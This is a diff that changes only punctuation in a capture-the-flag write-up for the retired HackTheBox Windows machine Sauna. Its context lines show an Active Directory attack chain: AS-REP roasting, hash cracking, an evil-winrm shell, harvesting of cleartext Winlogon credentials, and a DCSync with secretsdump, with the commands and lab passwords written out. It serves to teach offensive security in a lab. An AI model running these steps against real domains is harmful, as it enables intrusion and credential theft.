@@ -1,10 +1,10 @@
-# Sauna — HackTheBox
+# Sauna - HackTheBox
 
 **Active Directory · Easy · Windows**
 
 | | |
 |---|---|
-| **Target** | 10.129.29.7 — SAUNA.EGOTISTICAL-BANK.LOCAL |
+| **Target** | 10.129.29.7 - SAUNA.EGOTISTICAL-BANK.LOCAL |
 | **Domain** | EGOTISTICAL-BANK.LOCAL |
 | **Foothold** | AS-REP Roasting → fsmith |
 | **Privilege Escalation** | Winlogon cleartext creds → svc_loanmgr → DCSync |
@@ -17,7 +17,7 @@
 | # | Step | Result |
 |---|---|---|
 | 01 | Nmap | AD box, WinRM open, IIS site on port 80 |
-| 02 | Website — About Us page | 6 employee names scraped |
+| 02 | Website - About Us page | 6 employee names scraped |
 | 03 | AS-REP Roasting | fsmith hash |
 | 04 | Hashcat -m 18200 rockyou | `fsmith:Thestrokes23` in ~10 seconds |
 | 05 | Evil-WinRM | Shell as fsmith |
@@ -30,7 +30,7 @@
 
 ## Recon
 
-Standard AD enumeration first. Add the host, sync the clock (nmap showed a 7-hour skew — Kerberos will reject anything outside 5 minutes), then scan.
+Standard AD enumeration first. Add the host, sync the clock (nmap showed a 7-hour skew - Kerberos will reject anything outside 5 minutes), then scan.
 
 ```bash
 echo "10.129.29.7 EGOTISTICAL-BANK.LOCAL sauna.EGOTISTICAL-BANK.LOCAL sauna" | sudo tee -a /etc/hosts
@@ -38,14 +38,14 @@ sudo ntpdate -u 10.129.29.7
 nmap -sC -sV 10.129.29.7
 ```
 
-Nothing surprising — standard AD ports. The interesting ones:
+Nothing surprising - standard AD ports. The interesting ones:
 
 | Port | Service |
 |---|---|
-| 80 | IIS 10.0 — corporate website |
+| 80 | IIS 10.0 - corporate website |
 | 88 | Kerberos |
-| 389 / 3268 | LDAP — domain `EGOTISTICAL-BANK.LOCAL` |
-| 5985 | WinRM — direct shell if we get creds |
+| 389 / 3268 | LDAP - domain `EGOTISTICAL-BANK.LOCAL` |
+| 5985 | WinRM - direct shell if we get creds |
 
 Anonymous LDAP bind works but returns no user objects. The website is the way in.
 
@@ -53,7 +53,7 @@ Anonymous LDAP bind works but returns no user objects. The website is the way in
 gobuster dir -u http://10.129.29.7 -w /usr/share/wordlists/dirb/common.txt -x html,aspx,txt -t 40
 ```
 
-Only static HTML pages — `/about.html`, `/blog.html`, `/contact.html`. Nothing exploitable on the web side.
+Only static HTML pages - `/about.html`, `/blog.html`, `/contact.html`. Nothing exploitable on the web side.
 
 ---
 
@@ -99,7 +99,7 @@ EOF
 
 ## AS-REP Roasting
 
-When an account has pre-authentication disabled, the KDC will hand out a TGT fragment encrypted with that user's key — no password needed to ask for it. That encrypted blob is offline-crackable.
+When an account has pre-authentication disabled, the KDC will hand out a TGT fragment encrypted with that user's key - no password needed to ask for it. That encrypted blob is offline-crackable.
 
 ```bash
 impacket-GetNPUsers EGOTISTICAL-BANK.LOCAL/ \
@@ -140,7 +140,7 @@ evil-winrm -i 10.129.29.7 -u fsmith -p 'Thestrokes23'
 whoami /all
 ```
 
-`fsmith` is in `Remote Management Users`, `Medium Plus` integrity. No interesting privileges — no `SeImpersonate`, no `SeDebug`. Need to look elsewhere.
+`fsmith` is in `Remote Management Users`, `Medium Plus` integrity. No interesting privileges - no `SeImpersonate`, no `SeDebug`. Need to look elsewhere.
 
 ---
 
@@ -160,7 +160,7 @@ bloodhound &
 # drag and drop the zip
 ```
 
-The graph shows `SVC_LOANMGR` with DCSync rights on the domain object — `GetChanges` and `GetChangesAll`. That means if we can get to that account, we own the domain. Keep it in mind.
+The graph shows `SVC_LOANMGR` with DCSync rights on the domain object - `GetChanges` and `GetChangesAll`. That means if we can get to that account, we own the domain. Keep it in mind.
 
 Also from `net user /domain`: accounts are `Administrator`, `FSmith`, `HSmith`, `krbtgt`, `svc_loanmgr`.
 
@@ -185,7 +185,7 @@ There it is. `svc_loanmgr` in cleartext.
 
 ## DCSync
 
-`svc_loanmgr` has DCSync rights confirmed by BloodHound. No need to touch the machine — run secretsdump directly from Kali:
+`svc_loanmgr` has DCSync rights confirmed by BloodHound. No need to touch the machine - run secretsdump directly from Kali:
 
 ```bash
 impacket-secretsdump EGOTISTICAL-BANK.LOCAL/svc_loanmgr:'Moneymakestheworldgoround!'@10.129.29.7
@@ -221,12 +221,12 @@ type C:\Users\Administrator\Desktop\root.txt
 
 ## Notes
 
-**Clock skew.** Kerberos tolerates 5 minutes max. This box had a 7-hour offset — sync with `ntpdate` before anything Kerberos-related or everything will fail silently.
+**Clock skew.** Kerberos tolerates 5 minutes max. This box had a 7-hour offset - sync with `ntpdate` before anything Kerberos-related or everything will fail silently.
 
 **Winlogon AutoLogon.** Service accounts set up for autologon store their password in cleartext at `HKLM\...\Winlogon`. Worth checking immediately after foothold on any Windows box.
 
-**DCSync.** Abuses AD replication APIs. You don't need local access to the DC — just an account with `GetChanges` + `GetChangesAll`. secretsdump handles the rest over the network.
+**DCSync.** Abuses AD replication APIs. You don't need local access to the DC - just an account with `GetChanges` + `GetChangesAll`. secretsdump handles the rest over the network.
 
 ---
 
-*Sauna is a retired HackTheBox machine — published for educational purposes.*
+*Sauna is a retired HackTheBox machine - published for educational purposes.*
